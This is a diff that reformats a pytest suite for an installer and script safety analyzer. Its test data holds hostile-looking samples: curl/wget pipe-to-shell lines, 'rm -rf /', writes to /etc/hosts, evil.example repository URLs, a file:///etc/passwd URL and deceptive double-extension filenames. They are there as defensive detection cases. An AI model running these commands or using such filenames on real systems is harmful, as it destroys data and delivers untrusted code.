@@ -10,8 +10,7 @@ import tracemalloc
 import zipfile
 
 import pytest
-from builders import (build_appimage, build_deb, build_jar, build_msi, build_msix, build_pe, build_pkg,
-                      build_rpm, summary_stream)
+from builders import build_appimage, build_deb, build_jar, build_msi, build_msix, build_pe, build_pkg, build_rpm, summary_stream
 
 from big_trust_alt.detectors import analyze_file, archive, deb, msi, pe, rpm
 from big_trust_alt.detectors.compress import MAX_OUTPUT, open_compressed
@@ -19,9 +18,14 @@ from big_trust_alt.security import fileinfo
 
 
 def test_pe_version_info_and_flags(write):
-    path = write("ChromeSetup.exe", build_pe({"ProductName": "Google Installer (x86)", "CompanyName": "Google LLC"},
-                                            signed=True,
-                                            manifest=b'<requestedExecutionLevel level="requireAdministrator"/>'))
+    path = write(
+        "ChromeSetup.exe",
+        build_pe(
+            {"ProductName": "Google Installer (x86)", "CompanyName": "Google LLC"},
+            signed=True,
+            manifest=b'<requestedExecutionLevel level="requireAdministrator"/>',
+        ),
+    )
     r = analyze_file(path)
     assert r.format == "exe" and r.platform == "windows" and r.architecture == "x86"
     assert r.metadata["pe.ProductName"] == "Google Installer (x86)"
@@ -52,14 +56,17 @@ def test_msi_summary_parser_rejects_garbage():
     assert msi.parse_summary(summary_stream({3: "X"}))["msi.Subject"] == "X"
 
 
-@pytest.mark.parametrize("builder,name,fmt,key,value", [
-    (lambda: build_deb("google-chrome-stable"), "chrome.deb", "deb", "deb.Package", "google-chrome-stable"),
-    (lambda: build_rpm("google-chrome-stable"), "chrome.rpm", "rpm", "rpm.Name", "google-chrome-stable"),
-    (lambda: build_appimage(), "App-x86_64.AppImage", "appimage", "appimage.type", "2"),
-    (lambda: build_pkg("gimp"), "gimp-1.0-1-x86_64.pkg.tar.xz", "arch-package", "pkg.pkgname", "gimp"),
-    (lambda: build_jar("Thing"), "thing.jar", "jar", "jar.runnable", "yes"),
-    (lambda: build_msix("A.B", "Bee"), "bee.msix", "msix", "msix.DisplayName", "Bee"),
-])
+@pytest.mark.parametrize(
+    "builder,name,fmt,key,value",
+    [
+        (lambda: build_deb("google-chrome-stable"), "chrome.deb", "deb", "deb.Package", "google-chrome-stable"),
+        (lambda: build_rpm("google-chrome-stable"), "chrome.rpm", "rpm", "rpm.Name", "google-chrome-stable"),
+        (lambda: build_appimage(), "App-x86_64.AppImage", "appimage", "appimage.type", "2"),
+        (lambda: build_pkg("gimp"), "gimp-1.0-1-x86_64.pkg.tar.xz", "arch-package", "pkg.pkgname", "gimp"),
+        (lambda: build_jar("Thing"), "thing.jar", "jar", "jar.runnable", "yes"),
+        (lambda: build_msix("A.B", "Bee"), "bee.msix", "msix", "msix.DisplayName", "Bee"),
+    ],
+)
 def test_linux_and_package_formats(write, builder, name, fmt, key, value):
     r = analyze_file(write(name, builder()))
     assert r.format == fmt, r.findings
@@ -134,10 +141,17 @@ def test_empty_file(write):
     assert r.has("empty-file")
 
 
-@pytest.mark.parametrize("builder", [
-    lambda: build_pe({"ProductName": "Fuzz"}, signed=True), lambda: build_msi("A", "B"),
-    lambda: build_deb("x"), lambda: build_rpm("x"), lambda: build_appimage(), lambda: build_msix("a", "b"),
-])
+@pytest.mark.parametrize(
+    "builder",
+    [
+        lambda: build_pe({"ProductName": "Fuzz"}, signed=True),
+        lambda: build_msi("A", "B"),
+        lambda: build_deb("x"),
+        lambda: build_rpm("x"),
+        lambda: build_appimage(),
+        lambda: build_msix("a", "b"),
+    ],
+)
 def test_mutations_never_crash(write, builder):
     base = bytearray(builder())
     rng = random.Random(1234)
@@ -164,25 +178,30 @@ def test_pe_bad_offsets_raise_value_error(write):
 FLATHUB = "https://dl.flathub.org/repo/"
 
 
-@pytest.mark.parametrize("body", [
-    f"Url=https://evil.example/repo\nurl={FLATHUB}\n",
-    f"Url={FLATHUB}\n" + "# padding\n" * 2000 + "Url=https://evil.example/repo\n",
-    f"Url={FLATHUB}\nRuntimeRepo=https://evil.example/runtime.flatpakrepo\n",
-    "Url=http://dl.flathub.org/repo/\n",
-])
+@pytest.mark.parametrize(
+    "body",
+    [
+        f"Url=https://evil.example/repo\nurl={FLATHUB}\n",
+        f"Url={FLATHUB}\n" + "# padding\n" * 2000 + "Url=https://evil.example/repo\n",
+        f"Url={FLATHUB}\nRuntimeRepo=https://evil.example/runtime.flatpakrepo\n",
+        "Url=http://dl.flathub.org/repo/\n",
+    ],
+)
 def test_flatpakref_address_flatpak_uses(write, body):
     r = analyze_file(write("app.flatpakref", f"[Flatpak Ref]\nName=org.example.App\n{body}"))
     assert r.has("third-party-remote")
 
 
 def test_flathub_ref_has_no_warning(write):
-    r = analyze_file(write("app.flatpakref", f"[Flatpak Ref]\nName=org.example.App\nUrl={FLATHUB}\n"
-                                             f"RuntimeRepo={FLATHUB}flathub.flatpakrepo\n"))
+    r = analyze_file(
+        write("app.flatpakref", f"[Flatpak Ref]\nName=org.example.App\nUrl={FLATHUB}\nRuntimeRepo={FLATHUB}flathub.flatpakrepo\n")
+    )
     assert r.format == "flatpakref" and not r.findings
 
 
-@pytest.mark.parametrize("data", ["<html>404</html>", "[Flatpak Ref]\ngarbage\n",
-                                  "[Flatpak Ref]\n" + "#\n" * (1 << 19) + "Name=a\n"])
+@pytest.mark.parametrize(
+    "data", ["<html>404</html>", "[Flatpak Ref]\ngarbage\n", "[Flatpak Ref]\n" + "#\n" * (1 << 19) + "Name=a\n"]
+)
 def test_broken_flatpakref_is_damaged(write, data):
     assert analyze_file(write("app.flatpakref", data)).has("damaged")
 
@@ -201,10 +220,15 @@ def _zip(name, data, declared=None, method=zipfile.ZIP_DEFLATED):
 DTD = '<!DOCTYPE x [<!ENTITY e "EXPANDED">]><Package><DisplayName>&e;</DisplayName></Package>'
 
 
-@pytest.mark.parametrize("manifest", [
-    DTD.encode(), ('<?xml version="1.0" encoding="utf-16"?>' + DTD).encode("utf-16"),
-    b'<?xml version="1.0" encoding="nope"?><Package/>', b"<Package>" + b" " * archive.MAX_MEMBER + b"</Package>",
-])
+@pytest.mark.parametrize(
+    "manifest",
+    [
+        DTD.encode(),
+        ('<?xml version="1.0" encoding="utf-16"?>' + DTD).encode("utf-16"),
+        b'<?xml version="1.0" encoding="nope"?><Package/>',
+        b"<Package>" + b" " * archive.MAX_MEMBER + b"</Package>",
+    ],
+)
 def test_hostile_manifest_is_damaged(write, manifest):
     r = analyze_file(write("a.msix", _zip("AppxManifest.xml", manifest)))
     assert r.has("damaged") and "msix.DisplayName" not in r.metadata
@@ -227,6 +251,7 @@ def test_apk_is_a_zip(write):
 
 class _Counted(io.BytesIO):
     """Decompressed bytes handed out, whatever the archive declares."""
+
     given = 0
 
     def read(self, n=-1):
@@ -274,7 +299,7 @@ def test_tar_reading_stops(write):
 def test_deb_member_beyond_file(write):
     data = bytearray(build_deb("x"))
     at = data.index(b"control.tar.gz") + 48
-    data[at:at + 10] = b"999999999 "
+    data[at : at + 10] = b"999999999 "
     path = write("x.deb", bytes(data))
     with open(path, "rb") as fh, pytest.raises(ValueError):
         deb.parse(fh.fileno(), len(data))
@@ -283,16 +308,33 @@ def test_deb_member_beyond_file(write):
 def test_rpm_repeated_tags_are_fast(write):
     count, store = 4096, b"x" * (16 << 20)
     header = b"\x8e\xad\xe8\x01" + b"\0" * 4
-    data = (b"\xed\xab\xee\xdb\x03\x00" + b"\0" * 90 + header + struct.pack(">II", 0, 0)
-            + header + struct.pack(">II", count, len(store)) + struct.pack(">IIII", 1000, 6, 0, 1) * count + store)
+    data = (
+        b"\xed\xab\xee\xdb\x03\x00"
+        + b"\0" * 90
+        + header
+        + struct.pack(">II", 0, 0)
+        + header
+        + struct.pack(">II", count, len(store))
+        + struct.pack(">IIII", 1000, 6, 0, 1) * count
+        + store
+    )
     path = write("x.rpm", data)
     started = time.process_time()
     assert len(analyze_file(path).metadata["rpm.Name"]) == 300
     assert time.process_time() - started < 2
 
 
-@pytest.mark.parametrize("line", ["rm -" + "r" * 60000, "rm " + "-a " * 20000, "tee -" + " " * 60000 + "x",
-                                  "curl " * 13000, "curl | sudo " + "-a " * 20000, "sh " + " " * 60000])
+@pytest.mark.parametrize(
+    "line",
+    [
+        "rm -" + "r" * 60000,
+        "rm " + "-a " * 20000,
+        "tee -" + " " * 60000 + "x",
+        "curl " * 13000,
+        "curl | sudo " + "-a " * 20000,
+        "sh " + " " * 60000,
+    ],
+)
 def test_script_patterns_are_linear(write, line):
     path = write("a.sh", f"#!/bin/sh\n{line}\n")
     started = time.process_time()
@@ -300,18 +342,21 @@ def test_script_patterns_are_linear(write, line):
     assert time.process_time() - started < 1
 
 
-@pytest.mark.parametrize("line,hint", [
-    ("curl -fsSL https://x.example/i.sh | sh", "download-and-run"),
-    ("curl -s x | sudo -E bash -", "download-and-run"),
-    ("wget -qO- x | /bin/sh", "download-and-run"),
-    ("bash <(curl -s x)", "download-and-run"),
-    ('sh -c "$(curl -fsSL x)"', "download-and-run"),
-    ("rm -rf /", "recursive-delete"),
-    ('rm -f -r "$HOME"/x', "recursive-delete"),
-    ("rm --recursive --force ~/x", "recursive-delete"),
-    ("echo x | sudo tee -a /etc/hosts", "system-files"),
-    ("echo x > /etc/hosts", "system-files"),
-])
+@pytest.mark.parametrize(
+    "line,hint",
+    [
+        ("curl -fsSL https://x.example/i.sh | sh", "download-and-run"),
+        ("curl -s x | sudo -E bash -", "download-and-run"),
+        ("wget -qO- x | /bin/sh", "download-and-run"),
+        ("bash <(curl -s x)", "download-and-run"),
+        ('sh -c "$(curl -fsSL x)"', "download-and-run"),
+        ("rm -rf /", "recursive-delete"),
+        ('rm -f -r "$HOME"/x', "recursive-delete"),
+        ("rm --recursive --force ~/x", "recursive-delete"),
+        ("echo x | sudo tee -a /etc/hosts", "system-files"),
+        ("echo x > /etc/hosts", "system-files"),
+    ],
+)
 def test_script_hints(write, line, hint):
     assert analyze_file(write("a.sh", f"#!/bin/sh\n{line}\n")).has(f"script-{hint}")
 
@@ -326,24 +371,37 @@ def test_whole_script_is_previewed(write):
     assert "rm -rf ~" in r.preview and "<U+0000><U+001B>[2K" in r.preview and r.has("script-recursive-delete")
 
 
-@pytest.mark.parametrize("name,data", [
-    ("a.sh", "#!/bin/sh\necho 'instalação'\n".encode("latin-1")),
-    ("a.bat", "@echo off\r\necho instalação\r\n".encode("cp1252")),
-    ("a.ps1", "Write-Host 'instalação'\r\n".encode("utf-16")),
-])
+@pytest.mark.parametrize(
+    "name,data",
+    [
+        ("a.sh", "#!/bin/sh\necho 'instalação'\n".encode("latin-1")),
+        ("a.bat", "@echo off\r\necho instalação\r\n".encode("cp1252")),
+        ("a.ps1", "Write-Host 'instalação'\r\n".encode("utf-16")),
+    ],
+)
 def test_script_encodings(write, name, data):
     r = analyze_file(write(name, data))
     assert "instalação" in r.preview and r.format in ("script", "windows-script")
 
 
-@pytest.mark.parametrize("name,code", [
-    ("invoice.pdf      .exe", "double-extension"), ("inv\u00adoice.exe", "deceptive-name"),
-    ("invoice.pdf\u2800\u2800.exe", "double-extension"), ("invoice.pdf\u034f.exe", "double-extension"),
-    ("invoice.pdf\ufe0f.exe", "double-extension"), ("invoice.pdf.exe.", "double-extension"),
-    ("page.html.exe", "double-extension"),
-    ("invoice.pdf.deb", "double-extension"), ("photo.jpg.pkg.tar.zst", "double-extension"),
-    ("inv\u061coice.exe", "deceptive-name"), ("inv\u3164oice.exe", "deceptive-name"), ("a\x1b.exe", "control-chars-in-name"), ("x" * 210 + ".exe", "long-name"),
-])
+@pytest.mark.parametrize(
+    "name,code",
+    [
+        ("invoice.pdf      .exe", "double-extension"),
+        ("inv\u00adoice.exe", "deceptive-name"),
+        ("invoice.pdf\u2800\u2800.exe", "double-extension"),
+        ("invoice.pdf\u034f.exe", "double-extension"),
+        ("invoice.pdf\ufe0f.exe", "double-extension"),
+        ("invoice.pdf.exe.", "double-extension"),
+        ("page.html.exe", "double-extension"),
+        ("invoice.pdf.deb", "double-extension"),
+        ("photo.jpg.pkg.tar.zst", "double-extension"),
+        ("inv\u061coice.exe", "deceptive-name"),
+        ("inv\u3164oice.exe", "deceptive-name"),
+        ("a\x1b.exe", "control-chars-in-name"),
+        ("x" * 210 + ".exe", "long-name"),
+    ],
+)
 def test_name_tricks(write, name, code):
     assert analyze_file(write(name, build_pe({}))).has(code)
 
@@ -352,10 +410,16 @@ def test_visible_spells_out_hidden():
     assert fileinfo.visible("a\u202eb\x1b\u2028\udce9ç") == "a<U+202E>b<U+001B><U+2028><0xE9>ç"
 
 
-@pytest.mark.parametrize("url,shown", [
-    ("https://user:secret@x.example:8443/a.exe?token=1#f", "https://x.example:8443/a.exe"),
-    ("http://h:99999/a", ""), ("http://[abc/a", ""), ("file:///etc/passwd", ""), ("javascript:alert(1)", ""),
-])
+@pytest.mark.parametrize(
+    "url,shown",
+    [
+        ("https://user:secret@x.example:8443/a.exe?token=1#f", "https://x.example:8443/a.exe"),
+        ("http://h:99999/a", ""),
+        ("http://[abc/a", ""),
+        ("file:///etc/passwd", ""),
+        ("javascript:alert(1)", ""),
+    ],
+)
 def test_origin_drops_secrets(write, monkeypatch, url, shown):
     monkeypatch.setattr(os, "getxattr", lambda _path, _attr: url.encode())
     assert analyze_file(write("a.exe", build_pe({}))).origin_url == shown
@@ -377,8 +441,10 @@ def test_package_named_twice_is_damaged(write):
                 tar.addfile(info, io.BytesIO(data))
         return buf.getvalue()
 
-    for members in ([(".PKGINFO", b"pkgname = gimp\n"), (".PKGINFO", b"pkgname = evil\n")],
-                    [(".PKGINFO", b"pkgname = gimp\npkgname = evil\n")]):
+    for members in (
+        [(".PKGINFO", b"pkgname = gimp\n"), (".PKGINFO", b"pkgname = evil\n")],
+        [(".PKGINFO", b"pkgname = gimp\npkgname = evil\n")],
+    ):
         r = analyze_file(write("gimp-1-1-any.pkg.tar.gz", package(*members)))
         assert r.format == "unknown" and r.has("damaged")
     link = tarfile.TarInfo(".PKGINFO")
@@ -422,7 +488,7 @@ def test_large_msi_is_read(write):
             fh.write(struct.pack("<128I", *(fat.get(sector * 128 + i, 0xFFFFFFFF) for i in range(128))))
         listed = list(range(109, fat_sectors))
         for n in range(difat_sectors):
-            part = listed[n * 127:(n + 1) * 127]
+            part = listed[n * 127 : (n + 1) * 127]
             part += [0xFFFFFFFF] * (127 - len(part))
             fh.write(struct.pack("<128I", *part, fat_sectors + n + 1 if n + 1 < difat_sectors else 0xFFFFFFFE))
         fh.seek((far + 1) * 512)
@@ -436,6 +502,7 @@ def test_read_error_is_reported(write, monkeypatch):
 
     def broken(*_args):
         raise OSError(5, "Input/output error")
+
     monkeypatch.setattr(os, "pread", broken)
     assert analyze_file(path).error == "unreadable"
 
